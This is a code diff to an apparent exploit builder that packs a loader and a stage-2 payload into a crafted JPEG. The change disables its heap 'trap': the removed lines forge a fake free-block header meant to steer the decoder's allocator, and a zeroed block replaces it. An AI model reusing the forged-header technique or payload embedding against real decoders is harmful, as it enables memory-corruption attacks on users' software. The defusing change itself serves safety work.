@@ -85,7 +85,7 @@ def build_wide_jpeg(loader: bytes, art: Path | None, stage2: bytes) -> bytes:
     sys.path.insert(0, str(ROOT / "tools"))
     import block_forge
 
-    jpeg = block_forge.build(66, art)
+    jpeg = block_forge.build(0, art)   # 0 = trap disabled; see the note below
     if len(jpeg) >= JPEG_LIMIT:
         raise Refused(
             f"the JPEG is {len(jpeg)} bytes and must end before {JPEG_LIMIT:#x}. "
@@ -106,10 +106,12 @@ def build_wide_jpeg(loader: bytes, art: Path | None, stage2: bytes) -> bytes:
             raise Refused(f"stage 2 ({len(stage2)} bytes) does not fit in the member")
         member[STAGE2_OFFSET:STAGE2_OFFSET + len(stage2)] = stage2
 
-    # the false free block: a block header the decoder will take for free space.
-    # size 0x3010, free 1, next pointing back at itself so the list stays closed.
-    block = struct.pack("<III", 0x3010, 0x1, 0x24F00000 + FALSE_BLOCK)
-    member[FALSE_BLOCK:FALSE_BLOCK + len(block)] = block
+    # The false free block. Measured against malloc_core: of every possible header,
+    # only a ZEROED one is safe. size 0 makes malloc_core skip the walk entirely and
+    # return 0, which jpeg_parse handles ("no allocation"), so a zeroed block can
+    # never steer the decoder into unmapped memory. A non-zero one -- 0x42424242,
+    # 0x4E4342E2, anything -- is followed and faults. See docs/VERDICT.md.
+    member[FALSE_BLOCK:FALSE_BLOCK + 16] = bytes(16)
 
     return bytes(member)
 
